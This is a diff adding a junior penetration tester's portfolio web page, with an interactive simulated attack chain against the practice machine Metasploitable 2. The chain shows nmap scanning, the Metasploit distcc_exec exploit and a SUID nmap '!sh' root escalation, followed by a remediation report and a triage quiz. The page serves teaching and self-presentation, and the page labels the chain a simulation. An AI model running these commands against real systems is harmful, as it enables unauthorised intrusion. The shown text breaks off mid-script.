@@ -1,0 +1,510 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Abubakar Abdulkarim</title>
+<meta name="description" content="Abubakar Abdulkarim, junior penetration tester and cybersecurity graduate in Abuja, Nigeria. eJPT and Security+ certified, open to remote roles.">
+<meta name="claude:search" content="Personal portfolio website of Abubakar Abdulkarim, a junior penetration tester. Visitors scan a portrait that turns into text, run a simulated penetration test in a console, try a vulnerability triage challenge, and match a need to skills. Opens with a hacker-style connection sequence. Dark terminal design in black and phosphor green.">
+<meta property="og:title" content="Abubakar Abdulkarim, junior penetration tester">
+<meta property="og:description" content="Run a simulated pen test, try the triage challenge, and see my work.">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' fill='%23050806'/%3E%3Cpath d='M6 26 16 5l10 21h-6l-4-9-4 9z' fill='%2339ff88'/%3E%3C/svg%3E">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Archivo:wdth,wght@75..125,400..900&family=JetBrains+Mono:wght@400;700;800&display=swap" rel="stylesheet">
+<style>
+:root{color-scheme:dark;--sun:#39ff88;--ink:#e4f2e9;--dark:#03150b;--wall:#0b120e;--panel:#0f1914;--line:#28473a;--paper:#050806;--soft:#a3baad;--hot:#ff6350;--mono:"JetBrains Mono",ui-monospace,Menlo,monospace}
+*{box-sizing:border-box;min-width:0}
+html{scroll-behavior:smooth;scroll-padding-top:72px}
+body{margin:0;background:var(--paper);color:var(--ink);font:17px/1.55 Archivo,"Helvetica Neue",Arial,sans-serif;overflow-x:clip}
+h1,h2,h3,p,ul,dl,dd{margin:0;padding:0}ul{list-style:none}
+h1,h2{font-family:var(--mono);font-weight:800;line-height:1.08;letter-spacing:-.05em;text-wrap:balance}
+h2[data-cmd]:before{content:"root@abubakar:~# " attr(data-cmd);display:block;margin-bottom:18px;color:var(--sun);font-size:16px;font-weight:400;letter-spacing:0;line-height:1.4}
+h2{font-size:clamp(28px,4vw,48px);max-width:24ch}
+h3{font-size:20px;font-weight:750;line-height:1.25}
+a{color:inherit}
+button,input{font:inherit;color:inherit}
+button{cursor:pointer}
+:focus-visible{outline:3px solid var(--hot);outline-offset:3px}
+.band{padding:clamp(56px,8vw,112px) max(20px,calc((100vw - 1240px)/2),4vw)}
+.lead{max-width:60ch;margin-top:16px;font-size:18px}
+.btn{display:inline-flex;align-items:center;min-height:48px;padding:0 20px;border:2px solid var(--sun);background:none;color:var(--sun);font:700 16px var(--mono);text-decoration:none;transition:box-shadow .2s,background .2s}
+.btn.solid{background:var(--sun);color:var(--dark)}
+.btn:hover{box-shadow:0 0 26px #39ff8880}
+.row{display:flex;flex-wrap:wrap;gap:12px}
+
+nav{position:sticky;top:0;z-index:9;display:flex;gap:4px 24px;align-items:center;padding:0 max(20px,4vw);background:var(--paper);border-bottom:1px solid var(--line)}
+nav a{text-decoration:none;font:400 15px var(--mono);line-height:56px}
+nav a:hover{text-decoration:underline;text-decoration-thickness:3px;text-underline-offset:6px}
+nav a:first-child{margin-right:auto;font-weight:700;color:var(--sun)}
+
+.hero{position:relative;display:grid;grid-template-columns:minmax(0,1fr) min(50vw,calc(100vh - 58px),860px)}
+#rain{position:absolute;inset:0;width:100%;height:100%;opacity:.34}
+.intro{position:relative;display:flex;flex-direction:column;justify-content:center;gap:26px;padding:40px 4vw 40px max(20px,4vw)}
+h1{font-size:clamp(34px,4.7vw,76px);color:#fff;text-shadow:0 0 34px #39ff8873}
+h1:after{content:"";display:inline-block;width:.5em;height:.85em;margin-left:.12em;vertical-align:-.08em;background:var(--sun);animation:blink 1.1s steps(1) infinite}
+@keyframes blink{50%{opacity:0}}
+.intro p{font-size:clamp(18px,1.6vw,22px);line-height:1.42;max-width:34ch}
+.facts{display:flex;flex-wrap:wrap;gap:6px 22px;font:400 15px var(--mono);color:var(--sun)}
+.face{position:relative;align-self:end;aspect-ratio:1;overflow:hidden;touch-action:pan-y;cursor:crosshair}
+.face img,.face canvas{position:absolute;inset:0;width:100%;height:100%;display:block}
+/* Photo mood: raise brightness() towards 1 for a lighter picture */
+.face img{filter:brightness(.8) saturate(.82) contrast(1.05)}
+.face:before{content:"";position:absolute;inset:0;z-index:1;pointer-events:none;background:linear-gradient(90deg,#050806 0,#05080600 26%),linear-gradient(0deg,#050806d9 0,#05080600 34%),radial-gradient(circle at 50% 40%,#05080600 34%,#050806b3 88%),#0a5c3014}
+.face canvas{z-index:2}
+.face button{z-index:3;position:absolute;left:16px;bottom:16px;min-height:44px;padding:0 16px;border:1px solid var(--sun);background:var(--paper);color:var(--sun);font:700 15px var(--mono)}
+.face button:hover{background:var(--sun);color:var(--dark)}
+
+#lab{background:var(--wall);color:#fff}
+.bench{display:grid;grid-template-columns:minmax(0,5fr) minmax(0,7fr);gap:clamp(24px,4vw,56px);margin-top:40px}
+.zone{position:relative;border:2px solid #4d6b5c;padding:14px 16px 16px;font-weight:700;transition:background .5s,color .5s,border-color .5s}
+.zone .zone{margin-top:14px}
+.zone small{display:block;font-size:14px;font-weight:500;opacity:.85}
+.zone.in{background:var(--sun);color:var(--dark);border-color:var(--dark)}
+.zone.in .zone:not(.in){background:var(--wall);color:#fff}
+.zone.core{min-height:112px;display:flex;flex-direction:column;justify-content:center}
+.zone.core.in{background:var(--hot);color:#1d0300}
+.shut .zone.in,.shut .zone.core.in{background:#e4f2e9;color:var(--dark)}
+.box{display:flex;flex-direction:column}
+.box>.zone{flex:1}
+.box>p{margin-top:14px;font-size:16px;min-height:3.1em}
+.steps{display:grid;grid-template-columns:repeat(5,minmax(0,1fr));gap:4px;margin-bottom:4px}
+.steps button{min-height:48px;border:0;background:#1b2a22;color:#fff;font-weight:700;font-size:15px;padding:0 4px}
+.steps button.done{background:var(--sun);color:var(--dark)}
+.steps button.next{background:#fff;color:var(--dark)}
+.steps button:disabled{opacity:.5;cursor:not-allowed}
+.con{background:#020403;border:1px solid var(--line);display:flex;flex-direction:column;height:430px;font:14px/1.6 var(--mono)}
+#out{position:relative;flex:1;overflow-y:auto;padding:16px;white-space:pre-wrap;overflow-wrap:anywhere}
+#out b{color:var(--sun);font-weight:700}#out i{color:#a9aab2;font-style:normal}#out u{color:#ff8a75;text-decoration:none}
+.con form{display:flex;border-top:1px solid var(--line)}
+.con label{padding:13px 0 13px 16px;color:var(--sun);font-weight:700}
+.con input{flex:1;background:none;border:0;padding:0 10px;font-size:16px;color:#fff;outline-offset:-3px}
+.con form button{border:0;background:var(--sun);color:var(--dark);padding:0 20px;min-height:50px;font:700 16px Archivo,sans-serif}
+.note{margin-top:18px;font-size:15px;color:#c9cad0;max-width:80ch}
+
+.finds{margin-top:36px;border-top:2px solid var(--sun)}
+.finds li{display:grid;grid-template-columns:minmax(0,1fr) auto;gap:14px 32px;align-items:center;padding:22px 0;border-bottom:1px solid var(--line)}
+.finds p{color:var(--soft);font-size:16px}
+.sev{font-weight:700;color:var(--ink)}
+.pick{display:flex;gap:6px;flex-wrap:wrap}
+.pick button{min-height:46px;padding:0 16px;border:2px solid #5f8371;background:var(--panel);font-weight:700;font-size:16px}
+.pick button:hover:not(:disabled){background:#17402a;border-color:var(--sun)}
+.pick button:disabled{cursor:default;border-color:var(--line);color:#8ba396}
+.pick button.right{background:var(--sun);border-color:var(--sun);color:var(--dark)}
+.pick button.wrong{border-color:var(--hot);color:var(--hot);text-decoration:line-through}
+.finds .why{grid-column:1/-1;background:#10291c;color:var(--ink);padding:14px 18px}
+.score{display:flex;flex-wrap:wrap;gap:16px;align-items:center;margin-top:24px;font-size:20px;font-weight:750;min-height:48px}
+
+#skills{background:var(--wall)}
+.need{display:flex;flex-wrap:wrap;gap:8px;margin:32px 0 36px}
+.need button{min-height:48px;padding:0 18px;border:2px solid #5f8371;background:none;font-weight:700}
+.need button[aria-pressed=true]{background:var(--sun);border-color:var(--sun);color:var(--dark)}
+.match{display:grid;grid-template-columns:minmax(0,7fr) minmax(0,4fr);gap:clamp(28px,5vw,72px)}
+.tools{display:flex;flex-wrap:wrap;gap:4px 22px;font-size:clamp(21px,2.5vw,32px);font-weight:800;font-stretch:112%;line-height:1.35;letter-spacing:-.015em}
+.tools li{padding:0 8px;margin-left:-8px;transition:background .25s,color .25s;color:#769584}
+.tools .on{background:var(--sun);color:var(--dark)}
+.proof{background:var(--panel);border:1px solid var(--line);padding:26px;min-height:210px}
+.proof h3{font-size:clamp(24px,2.4vw,32px);line-height:1.12}.proof p{margin-top:16px;font-size:18px}
+
+.jobs{display:grid;gap:0;margin-top:40px}
+.job{display:grid;grid-template-columns:minmax(0,4fr) minmax(0,8fr);gap:12px 48px;padding:32px 0;border-top:1px solid var(--line)}
+.job strong{display:block;color:var(--sun);font-size:clamp(56px,7vw,92px);line-height:.95;font-weight:850;font-stretch:118%;letter-spacing:-.04em}
+.job span{color:var(--soft)}
+.job li{padding:8px 0 8px 22px;position:relative}
+.job li:before{content:"";position:absolute;left:0;top:17px;width:9px;height:9px;background:var(--sun)}
+.job h3{font-size:24px}
+
+#certs{background:var(--wall);color:#fff}
+.passes{display:grid;grid-template-columns:repeat(5,minmax(0,1fr));gap:16px;margin-top:40px}
+.pass{background:var(--panel);border:1px solid var(--line);padding:16px 18px 20px;border-radius:12px;display:flex;flex-direction:column;min-height:300px;transition:transform .25s}
+.pass:hover{transform:translateY(-8px) rotate(-1deg)}
+.pass:before{content:"";width:52px;height:11px;border-radius:9px;background:var(--paper);align-self:center;margin-bottom:26px}
+.pass b{font-size:30px;font-weight:850;font-stretch:112%;line-height:1;letter-spacing:-.02em}
+.pass p{margin:12px 0 18px;font-size:16px;line-height:1.35}
+.pass div{margin-top:auto;font-size:15px;line-height:1.4}
+.pass em{display:block;font-style:normal;font-weight:800;font-size:20px}
+.pass.top{background:var(--sun);color:var(--dark)}
+.pass.wip{background:none;color:#fff;border:2px dashed #c9cad0}
+.pass.wip:before{background:#c9cad0}
+.degree{margin-top:40px;font-size:20px}
+
+.mail{color:var(--sun);display:block;margin:28px 0;font-size:clamp(19px,4.3vw,54px);font-weight:850;font-stretch:108%;letter-spacing:-.03em;overflow-wrap:anywhere;line-height:1.1}
+footer{background:#020403;border-top:1px solid var(--line);padding:24px max(20px,4vw);display:flex;flex-wrap:wrap;gap:8px 32px;justify-content:space-between;font-size:15px}
+
+
+#boot{position:fixed;inset:0;z-index:99;background:#020403;color:var(--sun);display:flex;flex-direction:column;justify-content:center;padding:24px max(24px,10vw);font:clamp(13px,1.5vw,17px)/1.7 var(--mono);cursor:pointer;transition:opacity .35s}
+#boot[hidden]{display:none}#boot.off{opacity:0;pointer-events:none}
+#boot pre{margin:0;font:inherit;white-space:pre-wrap;min-height:calc(22em + clamp(32px,7vw,92px)*1.1)}
+#boot b{color:#fff}#boot i{font-style:normal;color:var(--soft)}
+#boot strong{display:block;margin-top:.5em;font-size:clamp(32px,7vw,92px);font-weight:800;line-height:1.05;letter-spacing:-.05em;color:#fff;text-shadow:0 0 40px var(--sun)}
+#boot button{align-self:flex-start;margin-top:20px;min-height:44px;padding:0 18px;border:1px solid var(--line);background:none;color:var(--soft);font:inherit}
+.again{border:0;background:none;padding:0;text-decoration:underline}
+@media(max-width:1000px){.passes{grid-template-columns:repeat(auto-fit,minmax(200px,1fr))}.pass{min-height:250px}}
+@media(max-width:820px){
+.hero{grid-template-columns:minmax(0,1fr)}.face{width:100%}.intro{gap:20px;padding-block:32px}h1{font-size:clamp(36px,9.6vw,64px)}
+nav{gap:18px}nav a:not(:first-child):not(.keep){display:none}
+.bench,.match,.job,.finds li{grid-template-columns:minmax(0,1fr)}
+}
+@media(max-width:480px){.steps button{font-size:13px}.pick button{flex:1;padding:0 8px}.con{font-size:12px}#out{padding:12px}}
+@media(prefers-reduced-motion:reduce){*,*:after{transition:none!important;animation:none!important;scroll-behavior:auto!important}}
+</style>
+</head>
+<body>
+<div id="boot" hidden><pre id="log" aria-hidden="true"></pre><button type="button">Skip intro</button></div>
+<script>
+/* Opening sequence. The details come from the visitor's own browser and are never stored or sent. */
+{
+  const el = document.getElementById('boot'), log = document.getElementById('log'), still = matchMedia('(prefers-reduced-motion:reduce)').matches;
+  const ua = navigator.userAgent;
+  const name = /Edg\//.test(ua) ? 'Edge' : /OPR\//.test(ua) ? 'Opera' : /Firefox\//.test(ua) ? 'Firefox' : /Chrome\//.test(ua) ? 'Chrome' : /Safari\//.test(ua) ? 'Safari' : 'unknown';
+  const os = /Android/.test(ua) ? 'Android' : /iPhone|iPad/.test(ua) ? 'iOS' : /Windows/.test(ua) ? 'Windows' : /Mac/.test(ua) ? 'macOS' : /Linux/.test(ua) ? 'Linux' : 'unknown';
+  let timers = [], live = false;
+  const end = () => {
+    if (!live) return; live = false; timers.forEach(clearTimeout); el.classList.add('off'); document.documentElement.style.overflow = '';
+    setTimeout(() => el.hidden = true, 360); dispatchEvent(new Event('booted'));
+  };
+  const play = () => {
+    const bar = n => '#'.repeat(n) + '.'.repeat(20 - n);
+    const lines = [
+      [150, '<b>[*] incoming connection detected</b>\n'], [350, '[*] fingerprinting visitor\n'],
+      [260, `<i>    system     </i>${os}\n`], [170, `<i>    browser    </i>${name}\n`],
+      [170, `<i>    screen     </i>${screen.width} x ${screen.height}\n`],
+      [170, `<i>    time zone  </i>${Intl.DateTimeFormat().resolvedOptions().timeZone || 'unknown'}\n`],
+      [170, `<i>    local time </i>${new Date().toLocaleTimeString()}\n`],
+      [420, '<i>    Only you can see this.\n    Nothing is saved or sent.</i>\n\n'],
+      [700, '[*] opening secure session\n'], [0, 'BAR'], [250, '\n<strong>ACCESS GRANTED</strong>']];
+    log.innerHTML = ''; el.hidden = false; el.classList.remove('off'); live = true; timers = [];
+    document.documentElement.style.overflow = 'hidden';
+    let t = 0;
+    for (const [d, h] of lines) {
+      t += d;
+      if (h === 'BAR') {
+        timers.push(setTimeout(() => log.insertAdjacentHTML('beforeend', '<span></span>'), t));
+        for (let i = 1; i <= 20; i++) timers.push(setTimeout(() => log.querySelector('span').textContent = `    [${bar(i)}] ${i * 5}%`, t += 38));
+      } else timers.push(setTimeout(() => log.insertAdjacentHTML('beforeend', h), t));
+    }
+    timers.push(setTimeout(end, t + 950));
+  };
+  el.addEventListener('click', end); addEventListener('keydown', end);
+  window.replayIntro = play;
+  if (!still && !location.hash) play();
+  window.introPlaying = () => live;
+}
+</script>
+<nav aria-label="Main">
+  <a href="#top">Abubakar Abdulkarim</a>
+  <a class="keep" href="#lab">Lab</a><a href="#triage">Triage</a><a href="#skills">Skills</a><a href="#work">Experience</a><a href="#certs">Certifications</a><a class="keep" href="#contact">Contact</a>
+</nav>
+
+<main>
+<header class="hero" id="top">
+  <canvas id="rain" aria-hidden="true"></canvas>
+  <div class="intro">
+    <h1>Abubakar Abdulkarim</h1>
+    <p>Junior penetration tester and cybersecurity graduate. I find the way in, prove it works, and write up how to close it.</p>
+    <div class="row"><a class="btn solid" href="#lab">Run a pen test with me</a><a class="btn" href="Abubakar_Abdulkarim_CV.pdf" download>Download CV</a></div>
+    <div class="facts"><span>eJPT certified</span><span>CompTIA Security+</span><span>Abuja, Nigeria</span><span>Open to remote roles</span></div>
+  </div>
+  <div class="face" id="face">
+    <img src="portrait.jpg" width="1080" height="1080" alt="Portrait of Abubakar Abdulkarim in a black suit, white shirt and clear-framed glasses">
+    <canvas id="lens" width="1080" height="1080" aria-hidden="true"></canvas>
+    <button id="scan" type="button">Scan portrait</button>
+  </div>
+</header>
+
+<section class="band" id="lab">
+  <h2 data-cmd="./break_in.sh">Break into a machine, one layer at a time</h2>
+  <p class="lead">This is the kind of attack chain I ran in my ethical hacking lab against Metasploitable 2. The first scan is done. Press the next step, or type in the console.</p>
+  <div class="bench">
+    <div class="box" id="box">
+      <div class="zone" data-z="1">Network<small>What is listening?</small>
+        <div class="zone" data-z="2">Service on port 3632<small>Is it weak?</small>
+          <div class="zone" data-z="3">User shell<small>Can I run commands?</small>
+            <div class="zone core" data-z="4">Root<small>Full control of the machine</small></div>
+          </div>
+        </div>
+      </div>
+      <p id="say" aria-live="polite"></p>
+    </div>
+    <div>
+      <div class="steps" id="steps"></div>
+      <div class="con">
+        <div id="out" tabindex="0" role="log" aria-label="Console output"></div>
+        <form id="form"><label for="cmd">$</label><input id="cmd" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="type next, or help"><button>Run</button></form>
+      </div>
+    </div>
+  </div>
+  <p class="note">Simulation: nothing here touches a real system. Metasploitable 2 is a practice machine built to be broken into, and the output is illustrative. Testing real systems needs written permission.</p>
+</section>
+
+<section class="band" id="triage">
+  <h2 data-cmd="cat scan_results.txt">Five findings, one afternoon. What gets fixed first?</h2>
+  <p class="lead">A scanner gives you a list. The job is deciding what matters. Make your call on each, then see how I would reason about it.</p>
+  <ul class="finds" id="finds"></ul>
+  <div class="score"><span id="score" aria-live="polite">0 of 5 decided</span><button class="btn" id="again" type="button" hidden>Try again</button></div>
+  <p style="color:var(--soft);font-size:15px;margin-top:10px">Example findings written for this exercise, not client data.</p>
+</section>
+
+<section class="band" id="skills">
+  <h2 data-cmd="ls skills/">What do you need done?</h2>
+  <div class="need" id="need"></div>
+  <div class="match"><ul class="tools" id="tools"></ul><div class="proof" aria-live="polite"><h3 id="ph"></h3><p id="pp"></p></div></div>
+</section>
+
+<section class="band" id="work">
+  <h2 data-cmd="cat experience.log">Where I have done it</h2>
+  <div class="jobs">
+    <article class="job"><div><strong>20+</strong><span>vulnerabilities identified and prioritised by risk</span></div><div><h3>Cybersecurity Intern, Upgraded Era</h3><ul><li>Scanned internal networks with Nessus and OpenVAS.</li><li>Validated findings by hand, simulating attacker techniques to confirm they were exploitable and cut false positives.</li><li>Supported hardening of Linux and Windows systems based on the results.</li></ul></div></article>
+    <article class="job"><div><strong>15+</strong><span>findings reported with remediation steps</span></div><div><h3>Network vulnerability assessment, lab project</h3><ul><li>Full-scope scanning of a simulated enterprise environment with Nmap and Nessus, delivered as a detailed report.</li><li>In a separate lab, exploited Metasploitable 2 to gain remote code execution and escalate privileges, then documented the full chain in a formal report.</li><li>Still training on TryHackMe and Hackviser: enumeration, exploitation, privilege escalation and web attacks.</li></ul></div></article>
+    <article class="job"><div><strong>NCCC</strong><span>Nigeria Police Force, National Cybercrime Center</span></div><div><h3>Cybercrime Trainee</h3><ul><li>Trained in digital forensics and evidence handling.</li><li>Analysed network logs for intrusion patterns and weak points.</li><li>Saw real-world threats and exploitation techniques from the law enforcement side.</li></ul></div></article>
+  </div>
+</section>
+
+<section class="band" id="certs">
+  <h2 data-cmd="ls certifications/">Four certifications earned, one under way</h2>
+  <div class="passes">
+    <div class="pass top"><b>eJPT</b><p>eLearnSecurity Junior Penetration Tester</p><div>INE Security<em>2026</em></div></div>
+    <div class="pass"><b>Security+</b><p>CompTIA Security+</p><div>CompTIA<em>2025</em></div></div>
+    <div class="pass"><b>CNSP</b><p>Certified Network Security Practitioner</p><div>The SecOps Group<em>2025</em></div></div>
+    <div class="pass"><b>CAP</b><p>Certified AppSec Practitioner</p><div>The SecOps Group<em>2025</em></div></div>
+    <div class="pass wip"><b>CEH v13</b><p>Certified Ethical Hacker</p><div>EC-Council<em>In progress</em></div></div>
+  </div>
+  <p class="degree"><strong>B.Sc. Cybersecurity</strong>, Al-Hikmah University, Nigeria, 2025</p>
+</section>
+
+<section class="band" id="contact">
+  <h2 data-cmd="./contact.sh">Hiring a junior penetration tester?</h2>
+  <p class="lead">I am based in Abuja and ready to join a remote security team.</p>
+  <a class="mail" href="mailto:kareemzykul77@gmail.com">kareemzykul77@gmail.com</a>
+  <div class="row"><button class="btn solid" id="copy" type="button">Copy email address</button><a class="btn" href="Abubakar_Abdulkarim_CV.pdf" download>Download CV</a></div>
+</section>
+</main>
+<footer><span>Abubakar Abdulkarim, 2026</span><button class="again" id="replay" type="button">Replay intro</button><a href="#top">Back to top</a></footer>
+
+<script src="portrait-map.js"></script>
+<script>
+{
+const $ = id => document.getElementById(id);
+const calm = matchMedia('(prefers-reduced-motion:reduce)').matches;
+
+/* ---------- Portrait that decodes into CV text ---------- */
+{
+  const cv = $('lens'), c = cv.getContext('2d'), S = 1080, N = 90, q = S / N;
+  const text = 'ABUBAKAR ABDULKARIM * PENETRATION TESTER * EJPT * SECURITY+ * CNSP * CAP * NMAP * METASPLOIT * BURP SUITE * WIRESHARK * NESSUS * OPENVAS * KALI LINUX * DIGITAL FORENSICS * '.replace(/ /g, '');
+  const layer = document.createElement('canvas'); layer.width = layer.height = S;
+  const paint = () => {
+    const l = layer.getContext('2d');
+    l.fillStyle = '#030705'; l.fillRect(0, 0, S, S);
+    l.font = '700 14px "JetBrains Mono",monospace'; l.textAlign = 'center'; l.textBaseline = 'middle';
+    for (let y = 0; y < N; y++) for (let x = 0; x < N; x++) {
+      const v = PORTRAIT_MAP[y][x] / 9;
+      l.fillStyle = `rgba(57,255,136,${v ** 1.5 * .55})`; l.fillRect(x * q, y * q, q, q);
+      l.fillStyle = v > .75 ? '#eafff2' : `rgba(57,255,136,${.16 + v})`;
+      l.fillText(text[(y * N + x) % text.length], x * q + q / 2, y * q + q / 2);
+    }
+  };
+  let px = 850, py = 850, sweeping = false;
+  const lens = () => {
+    c.clearRect(0, 0, S, S); c.save(); c.beginPath(); c.arc(px, py, 165, 0, 7); c.clip();
+    c.drawImage(layer, 0, 0); c.restore();
+    c.lineWidth = 6; c.strokeStyle = '#39ff88'; c.beginPath(); c.arc(px, py, 165, 0, 7); c.stroke();
+  };
+  const sweep = () => {
+    if (sweeping) return; sweeping = true; const t0 = performance.now(), T = calm ? 1 : 3600;
+    const f = t => {
+      const k = Math.min(1, Math.max(0, (t - t0) / T));
+      c.clearRect(0, 0, S, S);
+      // first half: text fills downward; second half: photo returns downward
+      const top = k < .55 ? 0 : (k - .55) / .45 * S, end = k < .45 ? k / .45 * S : S;
+      if (end - top >= 1) c.drawImage(layer, 0, top, S, end - top, 0, top, S, end - top);
+      c.fillStyle = '#39ff88'; c.fillRect(0, (k < .5 ? end : top) - 4, S, 8);
+      if (k < 1) requestAnimationFrame(f); else { sweeping = false; lens(); }
+    };
+    requestAnimationFrame(f);
+  };
+  paint(); lens();
+  document.fonts?.load('700 14px "JetBrains Mono"').then(() => { paint(); if (!sweeping) lens(); }).catch(() => {});
+  $('face').addEventListener('pointermove', e => {
+    const r = cv.getBoundingClientRect(); px = (e.clientX - r.left) / r.width * S; py = (e.clientY - r.top) / r.height * S;
+    if (!sweeping) lens();
+  });
+  $('scan').addEventListener('click', sweep);
+  if (!calm) { if (introPlaying()) c.drawImage(layer, 0, 0); else setTimeout(sweep, 700); addEventListener('booted', sweep); }
+}
+
+/* ---------- Falling characters behind the first screen ---------- */
+{
+  const cv = $('rain'), c = cv.getContext('2d'), set = '01<>/{}[]$#ABCDEF23456789', z = 18;
+  let drops = [], seen = true, last = 0;
+  const step = () => {
+    c.fillStyle = 'rgba(5,8,6,.13)'; c.fillRect(0, 0, cv.width, cv.height); c.font = `15px monospace`; c.fillStyle = '#39ff88';
+    drops.forEach((y, i) => { c.fillText(set[Math.random() * set.length | 0], i * z, y * z); drops[i] = y * z > cv.height && Math.random() > .96 ? 0 : y + 1; });
+  };
+  const size = () => {
+    cv.width = cv.clientWidth; cv.height = cv.clientHeight;
+    drops = Array.from({ length: Math.ceil(cv.width / z) }, () => Math.random() * cv.height / z | 0);
+    for (let i = 0; i < 40; i++) step();
+  };
+  const loop = t => { if (seen && t - last > 70) { last = t; step(); } requestAnimationFrame(loop); };
+  const rs = new ResizeObserver(size); rs.observe(cv);
+  const io = new IntersectionObserver(e => seen = e[0].isIntersecting); io.observe(cv);
+  if (!calm) requestAnimationFrame(loop);
+}
+
+/* ---------- Headings decrypt as they come into view ---------- */
+if (!calm) {
+  const set = '#$%&/<>[]{}01X';
+  const decode = el => {
+    if (el.dataset.busy) return; el.dataset.busy = 1;
+    const text = el.textContent, t0 = performance.now(), T = 750; el.setAttribute('aria-label', text);
+    const f = t => {
+      const n = Math.min(1, (t - t0) / T) * text.length;
+      el.textContent = [...text].map((ch, i) => i < n || ch === ' ' ? ch : set[Math.random() * set.length | 0]).join('');
+      if (n < text.length) requestAnimationFrame(f); else { el.textContent = text; delete el.dataset.busy; }
+    };
+    requestAnimationFrame(f);
+  };
+  const io = new IntersectionObserver(es => es.forEach(e => { if (e.isIntersecting) { io.unobserve(e.target); decode(e.target); } }), { threshold: .6 });
+  document.querySelectorAll('h2').forEach(h => io.observe(h));
+  const h1 = document.querySelector('h1'); addEventListener('booted', () => decode(h1)); h1.addEventListener('pointerenter', () => decode(h1));
+}
+$('replay').addEventListener('click', () => { scrollTo({ top: 0, behavior: 'instant' }); replayIntro(); });
+
+/* ---------- Attack chain lab ---------- */
+{
+  const T = '192.168.56.101';
+  const steps = [
+    { n: 'Scan', say: 'Several services are listening. The unusual one is distccd on port 3632, so I look there first.', o:
+`<b>$ nmap -sV -p- ${T}</b>
+<i>PORT      STATE  SERVICE      VERSION</i>
+21/tcp    open   ftp          vsftpd 2.3.4
+22/tcp    open   ssh          OpenSSH 4.7p1
+80/tcp    open   http         Apache httpd 2.2.8
+445/tcp   open   netbios-ssn  Samba smbd
+<u>3632/tcp  open   distccd      distccd v1</u>
+<i>(shortened)</i>` },
+    { n: 'Check', say: 'Confirmed vulnerable. A version number is only a hint, so I check before I attack.', o:
+`<b>$ nmap -p 3632 --script distcc-cve2004-2687 ${T}</b>
+3632/tcp open  distccd
+| distcc-cve2004-2687:
+|   distcc Daemon Command Execution
+|   State: <u>VULNERABLE (Exploitable)</u>
+|   IDs: CVE-2004-2687
+|_  Risk factor: High  CVSSv2: 9.3` },
+    { n: 'Exploit', say: 'I can run commands, but only as the low-privilege user daemon. Not finished yet.', o:
+`<b>msf6 > use exploit/unix/misc/distcc_exec</b>
+<b>msf6 > set RHOSTS ${T}</b>
+<b>msf6 > run</b>
+[*] Command shell session 1 opened
+<b>whoami</b>
+<u>daemon</u>` },
+    { n: 'Escalate', say: 'An old copy of nmap runs with root rights and can open a shell. That gives full control.', o:
+`<b>find / -perm -4000 -type f 2>/dev/null</b>
+/usr/bin/sudo
+/usr/bin/passwd
+<u>/usr/bin/nmap</u>
+<b>/usr/bin/nmap --interactive</b>
+<b>nmap> !sh</b>
+<b>whoami</b>
+<u>root</u>` },
+    { n: 'Report', say: 'The report is what the client keeps. Each step in the chain gets a fix, then a retest.', o:
+`<b>$ cat report.md</b>
+Finding   Remote code execution to root
+Severity  <u>Critical</u>
+Impact    Full control of the server,
+          from anywhere on the network
+<i>Fix, in this order</i>
+  1. Remove distccd or limit who connects
+  2. chmod u-s /usr/bin/nmap
+  3. Upgrade the unsupported system
+  4. Block port 3632 at the firewall
+  5. Retest to confirm the path is closed
+
+<i>Chain complete. Type reset to go again.</i>` }];
+  let at = 0;
+  const out = $('out');
+  const print = html => { out.insertAdjacentHTML('beforeend', `<div>${html}\n\n</div>`); out.scrollTop = out.lastChild.offsetTop - 12; };
+  const esc = s => s.replace(/[&<>"']/g, m => `&#${m.charCodeAt(0)};`);
+  $('steps').innerHTML = steps.map((s, i) => `<button type="button" id="step${i}">${s.n}</button>`).join('');
+  const show = () => {
+    steps.forEach((s, i) => { const b = $('step' + i); b.className = i < at ? 'done' : i === at ? 'next' : ''; b.disabled = i > at; });
+    document.querySelectorAll('[data-z]').forEach(z => z.classList.toggle('in', +z.dataset.z <= at));
+    $('box').classList.toggle('shut', at === 5);
+    $('say').textContent = at ? steps[at - 1].say : 'Ready. Start with a scan.';
+  };
+  const next = () => { if (at > 4) return print('<i>Chain complete. Type reset to go again.</i>'); print(steps[at].o); at++; show(); };
+  const reset = () => { at = 0; out.textContent = ''; show(); };
+  steps.forEach((s, i) => $('step' + i).addEventListener('click', () => { if (i === at) next(); else { print(s.o); $('say').textContent = s.say; } }));
+  const cmds = {
+    help: () => 'next      run the next step\nreset     start the lab again\nwhoami    who is behind this page\ncerts     certifications\nskills    tools I use\ncontact   how to reach me\nclear     clear the screen',
+    whoami: () => 'Abubakar Abdulkarim\nJunior penetration tester, Abuja, Nigeria',
+    certs: () => 'eJPT (2026)\nCompTIA Security+ (2025)\nCNSP (2025)\nCAP (2025)\nCEH v13 (in progress)',
+    skills: () => 'Nmap, Metasploit, Burp Suite, Wireshark,\nNessus, OpenVAS, Kali Linux',
+    contact: () => 'kareemzykul77@gmail.com',
+    sudo: () => 'Nice try. Get it in writing first.'
+  };
+  $('form').addEventListener('submit', e => {
+    e.preventDefault(); const raw = $('cmd').value.trim(), k = raw.toLowerCase().split(/\s+/)[0]; $('cmd').value = '';
+    if (!k || k === 'next') return next();
+    if (k === 'reset') return reset();
+    if (k === 'clear') return void (out.textContent = '');
+    print(`<b>$ ${esc(raw)}</b>\n` + (Object.hasOwn(cmds, k) ? cmds[k]() : `${esc(k)}: not found. Type help to see what works.`));
+  });
+  next();
+}
+
+/* ---------- Triage challenge ---------- */
+{
+  const opts = ['Fix today', 'Plan it in', 'Verify first'];
+  const finds = [
+    ['File server missing the MS17-010 patch', 'High', 'Internal Windows server, SMB open to every staff laptop.', 0, 'This is the EternalBlue flaw. Public exploits give full control with no password, and it was used to spread WannaCry. The scanner only says High, but it goes first.'],
+    ['Outdated OpenSSH version', 'Critical', 'Ubuntu server, fully patched last week. Flagged from its version banner alone.', 2, 'Ubuntu backports security fixes without changing the main version number, so banner checks often raise false alarms. I would check the package version before waking anyone up.'],
